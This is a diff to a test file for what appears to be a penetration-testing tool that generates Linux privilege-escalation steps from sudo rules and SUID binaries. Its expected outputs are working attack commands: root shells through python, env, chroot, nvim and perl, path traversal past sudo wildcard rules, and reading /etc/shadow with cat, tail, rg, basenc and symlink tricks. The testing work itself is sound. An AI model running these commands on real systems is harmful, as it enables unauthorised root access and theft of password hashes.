@@ -143,7 +143,7 @@ describe('privesc next steps: command audit fixes', () => {
   });
 
   it('gives wrappers the arguments they need', () => {
-    expect(first('timeout', 'sudo')).toMatch(/timeout 7d \/bin\/sh$/);
+    expect(first('timeout', 'sudo')).toMatch(/timeout --foreground 7d \/bin\/sh$/);
     expect(first('chroot', 'suid')).toMatch(/chroot \/ \/bin\/sh -p$/);
     expect(first('xargs', 'sudo')).toMatch(/xargs -a \/dev\/null sh$/);
     expect(first('su', 'sudo')).toMatch(/^sudo \S*su$/);
@@ -199,5 +199,61 @@ describe('privesc next steps: find wildcard and interpreter scripts', () => {
   it('tells you to check and change an interpreter script', () => {
     const [cmd] = steps('python3', '/opt/scripts/backup.py');
     expect(cmd).toBe('ls -la /opt/scripts/backup.py /opt/scripts/ && sudo /usr/bin/python3 /opt/scripts/backup.py');
+  });
+});
+
+describe('privesc next steps: wildcard rules and readers (full audit)', () => {
+  const wild = (name: string, sudoArgs: string) =>
+    buildEscalationSteps(resolveUnixBinary(name), resolveUnixBinary(name)!.defaultPath, 'sudo', { sudoArgs, hasNoPasswd: true }).map((c) => c.command);
+
+  it('runs interpreters on a script reached through ../', () => {
+    expect(wild('python3', '/var/log/app/*')[1]).toBe(`echo 'import os; os.execl("/bin/sh", "sh")' > /tmp/zb.py; sudo /usr/bin/python3 /var/log/app/../../../tmp/zb.py`);
+    expect(wild('perl', '/var/log/app/*.log')[1]).toMatch(/\/var\/log\/app\/\.\.\/\.\.\/\.\.\/tmp\/zb\.pl \/var\/log\/app\/y\.log$/);
+  });
+
+  it('points wrappers at /bin/sh through ../', () => {
+    expect(wild('env', '/var/log/app/*')[1]).toBe('sudo /usr/bin/env /var/log/app/../../../bin/sh -c sh');
+    expect(wild('chroot', '/var/log/app/*.log')[1]).toBe('sudo /usr/sbin/chroot /var/log/app/../../.. /bin/sh -c sh /var/log/app/y.log'.replace('/usr/sbin/chroot', resolveUnixBinary('chroot')!.defaultPath));
+  });
+
+  it('reads the target file through ../ or a symlink, never as a second argument', () => {
+    expect(wild('cat', '/var/log/app/*')[1]).toBe('sudo /usr/bin/cat /var/log/app/../../../etc/shadow'.replace('/usr/bin/cat', resolveUnixBinary('cat')!.defaultPath));
+    const uniq = wild('uniq', '/var/log/app/*.log')[1];
+    expect(uniq).toMatch(/^ln -sf \/etc\/shadow ~\/zb\.log; sudo \S+ \/var\/log\/app\/\.\.\/\.\.\/\.\.\$HOME\/zb\.log$/);
+  });
+
+  it('builds no wildcard card for tools that need an option or verb first', () => {
+    for (const name of ['awk', 'tar', 'timeout', 'apt', 'docker', 'git', 'xargs', 'nohup', 'script']) {
+      expect(wild(name, '/var/log/app/*'), name).toHaveLength(1);
+    }
+  });
+
+  it('fixes pattern-first and partial readers', () => {
+    const plain = (name: string) => buildEscalationSteps(resolveUnixBinary(name), '/usr/bin/' + name, 'sudo', { hasNoPasswd: true })[0].command;
+    expect(plain('rg')).toBe("sudo /usr/bin/rg '' /etc/shadow");
+    expect(plain('tail')).toBe('sudo /usr/bin/tail /etc/shadow -n +1');
+    expect(plain('basenc')).toBe('sudo /usr/bin/basenc /etc/shadow --base64 | base64 -d');
+    expect(plain('ptx')).toMatch(/^https:\/\/gtfobins/);
+  });
+
+  it('uses Lua for nvim and a clean environment for SUID perl', () => {
+    expect(buildEscalationSteps(resolveUnixBinary('nvim'), '/usr/bin/nvim', 'sudo', {})[0].command).toContain(':lua os.execute');
+    expect(buildEscalationSteps(resolveUnixBinary('perl'), '/usr/bin/perl', 'suid', {})[0].command).toContain('$ENV{PATH}="/bin:/usr/bin"');
+    expect(buildEscalationSteps(resolveUnixBinary('ruby'), '/usr/bin/ruby', 'suid', {})[0].command).toMatch(/^https:\/\/gtfobins/);
+  });
+});
+
+describe('privesc next steps: wildcard readers keep the suffix last', () => {
+  const wild = (name: string, sudoArgs: string) =>
+    buildEscalationSteps(resolveUnixBinary(name), '/usr/bin/' + name, 'sudo', { sudoArgs, hasNoPasswd: true }).map((c) => c.command);
+
+  it('ends the argument string with the .log symlink', () => {
+    expect(wild('tail', '/var/log/app/*.log')[1]).toBe('ln -sf /etc/shadow ~/zb.log; sudo /usr/bin/tail /var/log/app/../../../dev/null -n +1 $HOME/zb.log');
+    expect(wild('base32', '/var/log/app/*.log')[1]).toBe('ln -sf /etc/shadow ~/zb.log; sudo /usr/bin/base32 /var/log/app/../../..$HOME/zb.log | base32 -d');
+  });
+
+  it('drops cards that cannot match', () => {
+    expect(wild('basenc', '/var/log/app/*.log')).toHaveLength(1);
+    expect(wild('doas', '/var/log/app/*')).toHaveLength(1);
   });
 });
